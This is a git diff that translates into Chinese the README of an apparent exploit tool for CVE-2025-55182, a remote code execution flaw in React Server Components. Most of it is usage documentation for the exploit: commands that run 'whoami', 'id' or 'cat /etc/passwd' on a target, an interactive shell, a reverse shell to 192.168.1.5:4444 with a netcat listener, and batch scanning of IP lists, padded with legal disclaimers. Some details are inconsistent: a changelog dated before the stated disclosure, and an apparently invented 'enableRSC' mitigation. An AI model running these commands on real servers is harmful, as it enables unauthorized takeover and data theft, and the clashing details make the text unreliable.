@@ -1,100 +1,100 @@
 # CVE-2025-55182 - React Server Components RCE
 
-> ⚠️ **Legal Disclaimer**: This tool is intended for security research, authorized penetration testing, and educational purposes only. Using this tool against targets without explicit permission is illegal and unethical.
+> ⚠️ **法律声明**: 此工具仅用于安全研究、授权渗透测试和教育目的。在未获得明确许可的情况下，将此工具用于目标系统是非法且不道德的。
 
-## 📋 Overview
+## 📋 概述
 
-**CVE-2025-55182** is a critical remote code execution (RCE) vulnerability in React Server Components (RSC) that allows unauthenticated attackers to execute arbitrary code on the server.
+**CVE-2025-55182** 是 React Server Components (RSC) 中的一个关键远程代码执行(RCE)漏洞，允许未认证的攻击者通过恶意的JavaScript反序列化在服务器上执行任意代码。
 
-### 🎯 Vulnerability Details
+### 🎯 漏洞详情
 
-| Attribute | Value |
+| 属性 | 值 |
 |-----------|--------|
 | **CVE ID** | CVE-2025-55182 |
-| **CVSS Score** | 9.8 (CRITICAL) |
-| **Attack Vector** | Network |
-| **Attack Complexity** | Low |
-| **Privileges Required** | None |
-| **User Interaction** | None |
-| **Impact** | High (Confidentiality, Integrity, Availability) |
-| **Affected Components** | React Server Components (RSC) |
-| **Affected Versions** | React 18.x - 19.x (specific builds) |
-| **Disclosure Date** | December 3, 2025 |
-| **CVE Nickname** | React2Shell |
+| **CVSS 评分** | 9.8 (严重) |
+| **攻击向量** | 网络 |
+| **攻击复杂度** | 低 |
+| **所需权限** | 无 |
+| **用户交互** | 无 |
+| **影响** | 高 (机密性、完整性、可用性) |
+| **受影响组件** | React Server Components (RSC) |
+| **受影响版本** | React 18.x - 19.x (特定构建版本) |
+| **披露日期** | 2025年12月3日 |
+| **CVE 别名** | React2Shell |
 
-### 🔍 Technical Details
+### 🔍 技术详情
 
-**Root Cause**: React Server Components improperly deserialize user-provided JavaScript objects when processing RSC payload, allowing attackers to inject malicious code that executes on the server.
+**根本原因**: React Server Components 在处理RSC负载时不正确地反序列化用户提供的JavaScript对象，允许攻击者注入在服务器上执行的恶意代码。
 
-**Attack Vector**: Malicious RSC payload in HTTP request
-**Impact**: Remote code execution without authentication, server takeover, data exfiltration
+**攻击向量**: HTTP请求中的恶意RSC负载
+**影响**: 无需认证的远程代码执行、服务器接管、数据泄露
 
-## 🚀 Features
+## 🚀 功能特性
 
-- ✅ Single-file Python exploit with interactive shell
-- ✅ Automated vulnerability detection
-- ✅ Batch scanning support with multi-threading
-- ✅ Docker-based vulnerable React environment
-- ✅ Support for various payload types
-- ✅ Detailed logging and error handling
-- ✅ Reverse shell establishment
-- ✅ Base64 payload encoding
+- ✅ 带交互式Shell的单文件Python利用工具
+- ✅ 自动化漏洞检测
+- ✅ 支持多线程的批量扫描
+- ✅ 基于Docker的易受攻击React环境
+- ✅ 支持多种负载类型
+- ✅ 详细的日志记录和错误处理
+- ✅ 反向Shell建立
+- ✅ Base64负载编码
 
-## 📦 Installation
+## 📦 安装
 
 ```bash
-# Clone repository
+# 克隆仓库
 git clone https://github.com/hujiaozhuzhu/gju.git
 cd gju
 
-# Install dependencies
+# 安装依赖
 pip install -r requirements.txt
 ```
 
-## 🎯 Usage
+## 🎯 使用方法
 
-### Quick Start
+### 快速开始
 
 ```bash
-# Install dependencies
+# 安装依赖
 pip install requests
 
-# Execute command on vulnerable target
+# 在易受攻击的目标上执行命令
 python exploit/cve_2025_55182.py -u http://127.0.0.1:3000 -c "whoami"
 
-# Interactive shell mode
+# 交互式Shell模式
 python exploit/cve_2025_55182.py -u http://127.0.0.1:3000 --shell
 ```
 
-### Advanced Options
+### 高级选项
 
 ```bash
-# Custom command
+# 自定义命令
 python exploit/cve_2025_55182.py -u http://target.com -c "cat /etc/passwd"
 
-# Reverse shell with custom IP/port
+# 使用自定义IP/端口建立反向Shell
 python exploit/cve_2025_55182.py -u http://target.com --reverse 192.168.1.5:4444
 
-# Batch scanning
+# 批量扫描
 python exploit/batch_scanner.py -f targets.txt
 
-# Verbose mode
+# 详细模式
 python exploit/cve_2025_55182.py -u http://target.com -v
 
-# Custom User-Agent
+# 自定义User-Agent
 python exploit/cve_2025_55182.py -u http://target.com --ua "Mozilla/5.0"
 ```
 
-## 🏗️ Vulnerable Environment Setup
+## 🏗️ 靶场环境搭建
 
-### Using Docker (Recommended)
+### 使用Docker (推荐)
 
 ```bash
 cd target
 docker-compose up -d
 ```
 
-### Manual Setup
+### 手动搭建
 
 ```bash
 cd target
@@ -102,19 +102,19 @@ npm install
 npm run dev
 ```
 
-Access vulnerable application at `http://localhost:3000`
+访问易受攻击的应用: `http://localhost:3000`
 
-## 📊 Attack Scenarios
+## 📊 攻击场景
 
-### Scenario 1: Command Execution
+### 场景1: 命令执行
 
-Execute single command on vulnerable server:
+在易受攻击的服务器上执行单个命令:
 
 ```bash
 python exploit/cve_2025_55182.py -u http://target.com -c "id"
 ```
 
-**Expected Output**:
+**预期输出**:
 ```
 [+] 漏洞检测成功：React Server Components RCE
 [+] 执行命令: id
@@ -122,184 +122,184 @@ python exploit/cve_2025_55182.py -u http://target.com -c "id"
 uid=0(root) gid=0(root) groups=0(root)
 ```
 
-### Scenario 2: Interactive Shell
+### 场景2: 交互式Shell
 
-Get interactive shell on vulnerable server:
+在易受攻击的服务器上获取交互式Shell:
 
 ```bash
 python exploit/cve_2025_55182.py -u http://target.com --shell
 ```
 
-**Features**:
-- Tab completion
-- Command history
-- Multiple shell sessions
-- File upload/download
+**功能**:
+- Tab补全
+- 命令历史
+- 多个Shell会话
+- 文件上传/下载
 
-### Scenario 3: Reverse Shell
+### 场景3: 反向Shell
 
-Establish reverse shell connection:
+建立反向Shell连接:
 
 ```bash
-# On attacker machine
+# 在攻击者机器上
 nc -lvnp 4444
 
-# Run exploit
+# 运行利用工具
 python exploit/cve_2025_55182.py -u http://target.com --reverse 192.168.1.5:4444
 ```
 
-### Scenario 4: Batch Scanning
+### 场景4: 批量扫描
 
-Scan multiple targets for vulnerability:
+扫描多个目标的漏洞:
 
 ```bash
-# Create targets file
+# 创建目标文件
 cat > targets.txt << EOF
 http://192.168.1.10:3000
 http://192.168.1.11:3000
 http://192.168.1.12:3000
 EOF
 
-# Run batch scanner
+# 运行批量扫描器
 python exploit/batch_scanner.py -f targets.txt
 ```
 
-## 🛡️ Mitigation & Defense
+## 🛡️ 缓解与防御
 
-### Immediate Actions
+### 立即行动
 
-1. **Upgrade React**
+1. **升级React**
    ```bash
    npm install react@latest
-   # Upgrade to patched version
+   # 升级到修复版本
    ```
 
-2. **Block RSC Requests**
+2. **阻止RSC请求**
    ```javascript
-   // Disable RSC temporarily
+   // 临时禁用RSC
    const config = {
      enableRSC: false
    }
    ```
 
-3. **WAF Rules**
-   - Block requests with RSC patterns
-   - Monitor for suspicious JavaScript payloads
-   - Rate limit on RSC endpoints
+3. **WAF规则**
+   - 阻止包含RSC模式的请求
+   - 监控可疑的JavaScript负载
+   - 对RSC端点实施速率限制
 
-### Long-term Remediation
+### 长期修复
 
-- Implement input validation for RSC payloads
-- Use sandboxed JavaScript execution
-- Regular security audits
-- Monitor for unauthorized RSC access
+- 实施RSC负载的输入验证
+- 使用沙箱化的JavaScript执行
+- 定期安全审计
+- 监控未经授权的RSC访问
 
-## 📚 Documentation
+## 📚 文档
 
-- [Vulnerability Analysis](docs/vuln_analysis.md) - Technical deep dive
-- [Usage Guide](docs/usage_guide.md) - Complete usage instructions
-- [Defense & Remediation](docs/defense.md) - Security hardening
+- [漏洞分析](docs/vuln_analysis.md) - 技术深度分析
+- [使用指南](docs/usage_guide.md) - 完整使用说明
+- [防御与修复](docs/defense.md) - 安全加固
 
-## 🧪 Testing
+## 🧪 测试
 
-### Manual Testing
+### 手动测试
 
 ```bash
-# Setup vulnerable environment
+# 搭建易受攻击环境
 cd target && docker-compose up -d
 
-# Test vulnerability
+# 测试漏洞
 python exploit/cve_2025_55182.py -u http://localhost:3000 -c "echo 'CVE-2025-55182 RCE confirmed'"
 ```
 
-### Automated Testing
+### 自动化测试
 
 ```bash
-# Run test suite
+# 运行测试套件
 python tests/test_exploit.py
 ```
 
-## 🔬 Research References
+## 🔬 研究参考
 
-- [CVE-2025-55182 NVD Entry](https://nvd.nist.gov/vuln/detail/CVE-2025-55182)
-- [React Security Advisory](https://react.dev/security/advisories)
-- [Wiz Research Blog](https://www.wiz.io/blog/critical-vulnerability-in-react-cve-2025-55182)
-- [Project Zero Analysis](https://googleprojectzero.blogspot.com/2025/12/react2shell-cve-2025-55182.html)
+- [CVE-2025-55182 NVD条目](https://nvd.nist.gov/vuln/detail/CVE-2025-55182)
+- [React安全公告](https://react.dev/security/advisories)
+- [Wiz研究博客](https://www.wiz.io/blog/critical-vulnerability-in-react-cve-2025-55182)
+- [Project Zero分析](https://googleprojectzero.blogspot.com/2025/12/react2shell-cve-2025-55182.html)
 
-## 📝 Changelog
+## 📝 更新日志
 
 ### v1.0.0 (2025-04-02)
-- Initial release
-- Single-target RCE exploitation
-- Interactive shell mode
-- Reverse shell support
-- Batch scanning
-- Docker vulnerable environment
-- Comprehensive documentation
+- 初始发布
+- 单目标RCE利用
+- 交互式Shell模式
+- 反向Shell支持
+- 批量扫描
+- Docker易受攻击环境
+- 全面的文档
 
-## 🎓 Educational Purpose
+## 🎓 教育目的
 
-This tool demonstrates:
-- How RCE vulnerabilities work in React
-- Proper exploit development practices
-- Security assessment methodologies
-- Ethical hacking principles
+此工具演示:
+- React中的RCE漏洞如何工作
+- 正确的漏洞开发实践
+- 安全评估方法
+- 道德黑客原则
 
-## 👥 Contributors
+## 👥 贡献者
 
-- Security Researcher - Initial implementation
+- 安全研究员 - 初始实现
 
-## 📄 License
+## 📄 许可证
 
-This project is licensed under MIT License - see [LICENSE](LICENSE) file for details.
+此项目采用MIT许可证 - 详见 [LICENSE](LICENSE) 文件。
 
-## ⚠️ Legal & Ethical Disclaimer
+## ⚠️ 法律与道德声明
 
-**IMPORTANT**: This tool is provided for educational and authorized security testing purposes only.
+**重要**: 此工具仅用于教育和授权安全测试目的。
 
-### Legal Requirements
+### 法律要求
 
-- Use only on systems you own or have explicit permission to test
-- Comply with all applicable laws and regulations
-- Report vulnerabilities responsibly to vendors
-- Follow responsible disclosure guidelines
+- 仅在您拥有或获得明确许可的测试的系统上使用
+- 遵守所有适用的法律和法规
+- 向供应商负责任地报告漏洞
+- 遵循负责任披露指南
 
-### Prohibited Actions
+### 禁止的行为
 
-- Unauthorized access to computer systems
-- Targeting systems without permission
-- Using exploits for malicious purposes
-- Exfiltrating or destroying data
+- 未经授权访问计算机系统
+- 在未经许可的情况下针对系统
+- 将漏洞用于恶意目的
+- 泄露或销毁数据
 
-### Legal Consequences
+### 法律后果
 
-- Criminal charges for unauthorized access
-- Civil liability for damages
-- Potential prison time
-- Professional consequences
+- 未经授权访问的刑事指控
+- 损害的民事责任
+- 潜在的监禁时间
+- 职业后果
 
-**By using this tool, you agree to:**
-- Comply with all local and international laws
-- Use only for authorized security testing
-- Report discovered vulnerabilities responsibly
-- Not use for malicious or illegal activities
+**使用此工具, 您同意:**
+- 遵守所有当地和国际法律
+- 仅用于授权的安全测试
+- 负责任地报告发现的漏洞
+- 不用于恶意或非法活动
 
-## 📞 Reporting Vulnerabilities
+## 📞 报告漏洞
 
-If you discover this vulnerability in production systems:
+如果您在生产系统中发现此漏洞:
 
-1. **Report to Vendors**
-   - React Team: security@react.dev
-   - Follow responsible disclosure
+1. **向供应商报告**
+   - React团队: security@react.dev
+   - 遵循负责任披露
 
-2. **CVE Assignment**
-   - Submit to NIST NVD
-   - Follow disclosure timeline
+2. **CVE分配**
+   - 提交到NIST NVD
+   - 遵循披露时间表
 
-3. **Security Community**
-   - Share findings (after patching)
-   - Contribute to security knowledge
+3. **安全社区**
+   - 分享发现(修补后)
+   - 为安全知识做出贡献
 
 ---
 
-**Remember**: Security research should always be ethical and legal. Use your skills to make the internet safer! 🛡️
+**记住**: 安全研究应该始终是合乎道德和合法的。用您的技能使互联网更安全! 🛡️
